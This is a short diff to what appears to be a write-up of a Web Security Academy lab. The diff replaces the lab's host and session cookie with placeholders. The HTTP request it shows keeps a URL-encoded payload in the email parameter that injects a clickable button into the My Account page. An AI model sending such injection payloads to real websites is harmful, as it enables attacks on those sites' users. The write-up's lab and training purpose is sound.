@@ -29,8 +29,8 @@ If the `email` query parameter on `/my-account` is reflected directly into the D
 Request:
 ```http
 GET /my-account?email=hacker@evil-user.net%22%3E%3Cbutton%20class=%22button%22%20type=%22submit%22%3E%20Click%20me%20%3C/button HTTP/2
-Host: 0a1a006b03db066680d8034400e000fd.web-security-academy.net
-Cookie: session=nMwOL9aC7xzGQa7QP77tcsIIGHC6sRHg
+Host: <host>.web-security-academy.net
+Cookie: session=sess
 Sec-Ch-Ua: "Not:A-Brand";v="8", "Chromium";v="156"
 Sec-Ch-Ua-Mobile: ?0
 Sec-Ch-Ua-Platform: "Linux"
